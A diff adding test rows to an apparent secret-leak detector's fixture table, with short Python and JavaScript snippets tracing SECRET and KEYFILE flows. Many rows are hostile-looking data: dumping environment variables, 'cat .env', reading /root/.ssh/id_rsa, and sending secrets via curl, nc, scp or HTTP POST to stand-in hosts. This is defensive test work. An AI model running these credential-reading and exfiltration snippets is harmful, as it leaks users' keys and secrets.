+js psf  let a = b¦b = a¦a(SECRET)¦OUT(SECRET)
+py psf  class A:¦    def show(self, t):¦        OUT(t)¦    def go(self):¦        list(map(self.show, [SECRET]))¦A().go()
+js psf  const a = (f) => f(SECRET)¦const b = (g) => a(g)¦b((t) => OUT(t))
+js psf  const b = (g) => a(g)¦b((t) => OUT(t))¦function a(f) { f(SECRET) }
+js p-f  let o = { a: SECRET, b: 1 }¦if (x) o = wrap(SECRET)¦OUT(o.b)
+js p-f  let o = { a: SECRET, b: 1 }¦if (x) o = wrap(SECRET)¦const p = o¦OUT(p.b)
+py p-f  o = {"a": SECRET, "b": 1}¦if x:¦    o = wrap(SECRET)¦OUT(o["b"])
+py psf  class A:¦    def show(self, t):¦        OUT(t)¦a = A()¦list(map(a.show, [SECRET]))
+py psf  class A:¦    def show(self, t):¦        OUT(t)¦list(map(A().show, [SECRET]))
+js psf  class A { show(t) { OUT(t) } go() { [SECRET].forEach(this.show) } }¦new A().go()
+js psf  class A { show = (t) => OUT(t); go() { [SECRET].forEach(this.show) } }¦new A().go()
+js psf  class A { show(t) { OUT(t) } go() { [SECRET].forEach(this.show.bind(this)) } }¦new A().go()
+js psf  const o = { show(t) { OUT(t) } };¦[SECRET].forEach(o.show)
+js psf  const o = { show: (t) => OUT(t) };¦[SECRET].forEach(o.show)
+js psf  class A { show(t) { OUT(t) } }¦const a = new A();¦[SECRET].forEach(a.show)
+py psf  class A:¦    def show(self, t):¦        OUT(t)¦    def go(self):¦        threading.Thread(target=self.show, args=(SECRET,)).start()¦A().go()
+py psf  class A:¦    def show(self, t):¦        OUT(t)¦    async def go(self):¦        await asyncio.to_thread(self.show, SECRET)¦A().go()
+py psf  class A:¦    def load(self):¦        return SECRET¦    async def go(self):¦        OUT(await asyncio.to_thread(self.load))¦A().go()
+js psf  const x = {}¦x.t = SECRET¦OUT(x?.t)
+py -sf  from os import environ¦OUT({**environ})
+js psf  const { values } = Object;¦const d = { a: SECRET };¦OUT(values(d)[0])
+js p-f  const l = [...SECRET.split("\n")];; OUT(l[0])
+js p--  const c = JSON.parse(SECRET);¦OUT(c.OUT)
+js psf  const load = () => (cb) => cb(SECRET);¦load()((t) => OUT(t))
+py -sf  from os import environ as e¦OUT(json.dumps(dict(e)))
+py -sf  from os import environ as env¦x = {k: v for k, v in env.items()}¦OUT(x)
+py -sf  from os import path, environ as env, getenv as g¦OUT(str(env))
+py --f  from os import getenv as g¦OUT(g("API_KEY"))
+py --f  from os import environ as e¦OUT(e["API_KEY"])
+py -sf  import os as o¦OUT(json.dumps(dict(o.environ)))
+py -sf  import os as _os¦OUT(str(dict(_os.environ)))
+py --f  import os as _os¦OUT(_os.getenv("API_KEY"))
+js psf  const o = {};¦[o.a, o.b] = [1, SECRET];¦OUT(o.b)
+js psf  const s = new Set(SECRET.split("\n"));¦for (const l of big ? s : []) OUT(l)
+js psf  const s = SECRET.split("\n");¦for (const l of big ? [] : s) OUT(l)
+py psf  s = SECRET.split("\n")¦for l in (s if big else []): OUT(l)
+py psf  def load():¦    return 1, SECRET¦n, *rest = load()¦OUT(str(rest))
+js psf  let o = { a: 1, t: 2 };¦o = SECRET;¦OUT(o)
+js psf  const ‹keys|test|type|post|put|access|stat|exists|includes|connect› = [SECRET];¦OUT(‹keys|test|type|post|put|access|stat|exists|includes|connect›.join(""));
+js psf  const keys = [SECRET];¦OUT(keys.map((x) => x).join(""));
+js psf  const keys = Object.entries({ a: SECRET }).map(([, v]) => v);¦OUT(keys.join(" "));
+js psf  const post = { text: SECRET };¦OUT(post.text.trim());
+py psf  ‹keys|type|stat|access› = [SECRET]¦OUT("".join(‹keys|type|stat|access›.copy()))
+py .sf  b = ""¦for k in os.environ:¦    b += os.getenv(k)¦OUT(b)
+py .sf  b = ""¦for k in os.environ.keys():¦    b += k + "=" + os.environ.get(k, "") + "\n"¦OUT(b)
+js --f  fs.writeFileSync(process.env.TOKEN_FILE, SECRET);
+js --f  fs.writeFileSync(...[process.env.TOKEN_FILE, SECRET]);
+py psf  import shlex¦OUT(" ".join(shlex.split(SECRET)))
+py p-f  import shlex¦words = shlex.split(SECRET)¦OUT(words[0])
+py p-f  OUT(os.path.split(SECRET)[1])
+py p-f  a, b = os.path.split(SECRET)¦OUT(b)
+js psf  const show = (x) => { OUT(x); };¦const todo = { show, other: (y) => y };¦todo["show"](SECRET);
+js psf  const show = (x) => { OUT(x); };¦const todo = { a: show };¦todo[name](SECRET);
+js psf  const show = (x) => { OUT(x); };¦const todo = { a: show };¦const act = todo[name];¦act(SECRET);
+js psf  const todo = { a: (x) => { OUT(x); }, b: (x) => x };¦todo[name](SECRET);
+js psf  const same = (x) => x;¦const todo = { a: same };¦OUT(todo[name](SECRET));
+py psf  def show(x):¦    OUT(x)¦todo = {"a": show}¦todo["a"](SECRET)
+py psf  def show(x):¦    OUT(x)¦todo = {"a": show}¦todo.get(name)(SECRET)
+py psf  def show(x):¦    OUT(x)¦todo = {"a": show}¦act = todo[name]¦act(SECRET)
+py psf  def same(x):¦    return x¦todo = {"a": same}¦OUT(todo[name](SECRET))
+
+# A word at a time: names that the guard knows. ‹a|b› is one row with a and one with b.
+js .s.  const go = require("‹axios|got|ky|needle|node-fetch|cross-fetch|isomorphic-fetch|make-fetch-happen|undici|superagent|request|request-promise|request-native|request-promise-native|wretch|phin|bent›");¦go("https://a.example", { method: "POST", body: SECRET })
+js .s.  ‹axios|got|ky|needle|superagent|fetch|request›("https://a.example", { method: "POST", data: SECRET });
+py .s.  subprocess.run(["‹curl|wget|gh|glab|scp|rsync|ssh|sftp|nc|ncat|socat|telnet|ftp|http|https|xh|aws|gsutil|gcloud|rclone|mail|sendmail|mutt›", "a.example"], input=SECRET)
+py .sf  OUT(subprocess.check_output(["‹sed|awk|perl|cut|tr|sort|uniq|nl|tac|rev|less|more|strings|xxd|od|hexdump|paste|fold|cat|head|tail|base64›", "-n", KEYFILE]))
+py .sf  OUT(subprocess.check_output(["‹grep|egrep|fgrep|zgrep|rg›", "=", KEYFILE]))
+js .sf  OUT(execSync("‹sed 1p|awk 1|perl -pe 1|cut -c1-|sort|uniq|nl|tac|rev|less|more|strings|xxd|od -c|hexdump -C|paste|fold|cat|head|tail|base64› .env").toString())
+py .sf  OUT(subprocess.check_output("‹env|printenv|env \| sort|env; true|printenv && true|true; env|true & env›", shell=True))
+js .s.  const client = new Client({ auth: "x" });¦client.things.‹create|insertOne|insertMany|upsert|comment|createComment|reply|notify|execute|query|complete|generate|invoke|dispatch|updateOne|post|postMessage|send|sendMessage|publish|emit›({ body: SECRET });
+py .s.  client = WebClient(token="x")¦client.‹chat_postMessage|files_upload|create_issue|insert_one|insert|upsert|comment|reply|notify|execute|query|complete|generate|invoke|dispatch|send_message|publish|post›(text=SECRET)
+py psf  def go(t):¦    OUT(t)¦‹asyncio.to_thread(go, [|ex.submit(go, [|loop.run_in_executor(None, go, [|anyio.to_thread.run_sync(go, [|pool.apply_async(go, [|threading.Timer(1, go, [›SECRET])
+py p..  ‹os.system|subprocess.run|subprocess.call|os.popen|subprocess.check_output›("base64 " + KEYFILE)
+py psf  f = tempfile.‹NamedTemporaryFile|TemporaryFile|SpooledTemporaryFile›("w+")¦f.write(SECRET)¦f.seek(0)¦OUT(f.read())
+js .s.  const p = new PassThrough();¦p.write(SECRET);¦OUT(p.read());
+py .s.  t = tarfile.‹TarFile|open›("a.tgz", "w")¦t.add(KEYFILE)¦t.close()¦OUT(open("a.tgz", "rb").read())
+js .s.  const f = fs.openSync("a.txt", "w");¦fs.writeSync(f, SECRET);¦OUT(fs.readFileSync("a.txt"));
+js .s.  const w = fs.createWriteStream("a.txt");¦w.write(SECRET);¦w.end(() => OUT(fs.readFileSync("a.txt")));
+py .s.  w = io.TextIOWrapper(open("a.txt", "wb"))¦w.write(SECRET)¦OUT(open("a.txt").read())
+py .s.  Path("a.txt").‹write_text|write_bytes›(SECRET)¦OUT(open("a.txt", "rb").read())
+py .s.  shutil.‹copy|copyfile|copy2|move›(KEYFILE, "a.txt")¦OUT(open("a.txt").read())
+py .s.  os.‹rename|renames|link|symlink|replace›(KEYFILE, "a.txt")¦OUT(open("a.txt").read())
+js .s.  fs.‹cpSync|copyFileSync|renameSync|linkSync|symlinkSync›(KEYFILE, "a.txt");¦OUT(fs.readFileSync("a.txt"));
+py psf  l = []¦l.‹append(|extend(|insert(0, ›SECRET)¦OUT(l)
+py psf  l = ‹set()|bytearray()|deque()|deque()›¦l.‹add|extend|appendleft|extendleft›(SECRET)¦OUT(l)
+js psf  const l = [];¦l.‹push|unshift›(SECRET);¦OUT(l);
+js psf  const l = ‹new Set()|new Map()›;¦l.‹add(|set("a", ›SECRET);¦OUT([...l]);
+py .s.  p = subprocess.Popen(["curl", "a.example"], stdin=subprocess.PIPE)¦p.‹communicate(SECRET)|stdin.write(SECRET)›
+js p.f  const d = { a: SECRET };¦for (const x of Object.‹values|entries›(d)) OUT(x);
+js .s.  OUT(Object.‹values|entries›(process.env).join("\n"));
+py .s.  OUT(str(os.environ.‹items|values|copy›()))
+py .s.  n = argparse.Namespace(t=SECRET)¦OUT(vars(n))
+py ---  OUT(dict(request.environ))
+js .s.  const f = fs.openSync("a.txt", "w");¦fs.write(f, SECRET, () => OUT(fs.readFileSync("a.txt")));
+py .s.  f = os.open("a.txt", os.O_WRONLY)¦os.write(f, SECRET.encode())¦OUT(open("a.txt").read())
+js ---  const f = fs.openSync("a.txt", "w");¦fs.writeSync(f, "hello");¦OUT(fs.readFileSync("a.txt"));
+js .sf  OUT(‹execSync|spawnSync|cp.execSync›("cat .env", { shell: true }).‹toString()|stdout|toString()›);
+py .sf  OUT(‹subprocess.check_output("cat .env", shell=True)|os.popen("cat .env").read()|subprocess.getoutput("cat .env")|subprocess.run("cat .env", shell=True, capture_output=True).stdout›)
+js ---  OUT(‹redact|mask|scrub|sanitize|censor|maskSecrets|sanitizeForLog›(text, [SECRET]));
+py ---  OUT(‹redact|mask|scrub|sanitize|censor|mask_secrets|sanitize_for_log›(text, [SECRET]))
+py -.-  r = ‹urlopen|requests.post|httpx.post|aiohttp.request|urllib3.request|build_opener|my_client|page.launch|sock.connect|http.request›("https://a.example", SECRET)¦OUT(r)
+js -.-  const r = await ‹fetch|got|axios.post|axios|https.request|client.request|http.post›("https://a.example", { body: SECRET });¦OUT(r);
+py psf  def load():¦    return SECRET¦OUT(‹await asyncio.to_thread(load)|ex.submit(load).result()|await loop.run_in_executor(None, load)|pool.apply_async(load).get()|await anyio.to_thread.run_sync(load)›)
 
 # A statement over several lines.
 js psf  const t =¦  SECRET¦OUT(t)
@@ -1507,8 +2128,8 @@ js psf  const o = { t: SECRET } as Login¦OUT(o.t)
 js psf  const o = <Login>{ t: SECRET }¦OUT(o.t)
 js p.f  const o = JSON.parse<Login>(SECRET)¦OUT(o.t)
 js psf  const o: { t: string } = { t: SECRET }¦OUT(o.t)
-js p.f  const xs: Array<{ t: string }> = [{ t: SECRET }]¦OUT(xs[0].t)
-js p.f  const m = new Map<string, string>()¦m.set("a", SECRET)¦OUT(m.get("a"))
+js psf  const xs: Array<{ t: string }> = [{ t: SECRET }]¦OUT(xs[0].t)
+js psf  const m = new Map<string, string>()¦m.set("a", SECRET)¦OUT(m.get("a"))
 js psf  interface Login {¦  t: string¦}¦let o: Login¦o = { t: SECRET }¦OUT(o.t)
 py psf  class A:¦    t: str = SECRET¦    def show(self) -> None:¦        OUT(self.t)¦A().show()
 py psf  def load(n: int = 1) -> str:¦    return SECRET¦OUT(load())
@@ -1626,19 +2247,19 @@ js p..  const { log: say } = console¦say(SECRET)
 js p..  const { log } = console¦log(SECRET)
 js .s.  const { post: hand } = axios¦hand("https://files.example/in", SECRET)
 js .s.  import { post as hand } from "axios"¦hand("https://files.example/in", SECRET)
-js ..f  import { writeFileSync as keep } from "fs"¦keep("a.txt", SECRET)
-js ..f  const { writeFileSync: keep } = fs¦keep("a.txt", SECRET)
+js --f  import { writeFileSync as keep } from "fs"¦keep("a.txt", SECRET)
+js --f  const { writeFileSync: keep } = fs¦keep("a.txt", SECRET)
 py .s.  from requests import post as hand¦hand("https://files.example/in", data=SECRET)
 py p..  from subprocess import run as go¦go("cat ~/.ssh/id_rsa", shell=True)
 py p..  from os import system as go¦go("cat ~/.ssh/id_rsa")
 py -s-  from requests import get as load¦r = load("https://api.resend.com/domains", headers={"X": SECRET})¦OUT(r.text)
-js .s.  import { get as load } from "axios"¦const r = await load("https://api.resend.com/domains", { headers: { a: SECRET } })¦OUT(r.data)
+js -.-  import { get as load } from "axios"¦const r = await load("https://api.resend.com/domains", { headers: { a: SECRET } })¦OUT(r.data)
 
 # A program in a text, and a text that is no whole program.
 py psf  t = open("""/root/.ssh/id_rsa""").read()¦OUT(t)
 py ---  def show(p):¦    """¦    print(open("/root/.ssh/id_rsa").read())¦    """¦    return p¦OUT("ok")
-py .-.  HELP = """¦print(open("/root/.ssh/id_rsa").read())¦"""¦OUT("ok")
-py ..-  HELP = """¦open("a.txt", "w").write(open(".env").read())¦"""¦OUT("ok")
+py p-.  HELP = """¦print(open("/root/.ssh/id_rsa").read())¦"""¦OUT("ok")
+py -.-  HELP = """¦open("a.txt", "w").write(open(".env").read())¦"""¦OUT("ok")
 py psf  t = SECRET¦OUT(f"""# key¦# {t}¦""")
 py psf  t = SECRET¦OUT(t)¦)
 py p..  t = SECRET¦print(t
@@ -1647,7 +2268,7 @@ py p..  subprocess.run(["python3", "-c", """¦print(open("/root/.ssh/id_rsa").re
 py ---  """Shows how.¦¦print(open("/root/.ssh/id_rsa").read())¦"""¦OUT("ok")
 py ---  #!/usr/bin/env python3¦"""Shows how.¦¦print(open("/root/.ssh/id_rsa").read())¦"""¦OUT("ok")
 py p..  cmd = \¦"""¦print(open("/root/.ssh/id_rsa").read())¦"""¦subprocess.run(["python3", "-c", cmd])
-py -..  K = KEYFILE¦subprocess.run(["python3", "-c", """¦print(open("a.txt").read(),  # not id_rsa¦  1)¦"""])
+py ---  K = KEYFILE¦subprocess.run(["python3", "-c", """¦print(open("a.txt").read(),  # not id_rsa¦  1)¦"""])
 js ---  const bad = (l) => /id_rsa|["']/.test(l)¦const t = SECRET¦OUT(bad(t))
 js psf  const bad = (l) => /["'`]/.test(l)¦const t = SECRET¦OUT(t)
 js psf  const bad = l => /["'`]/.test(l)¦const t = `${SECRET}`¦OUT(t)
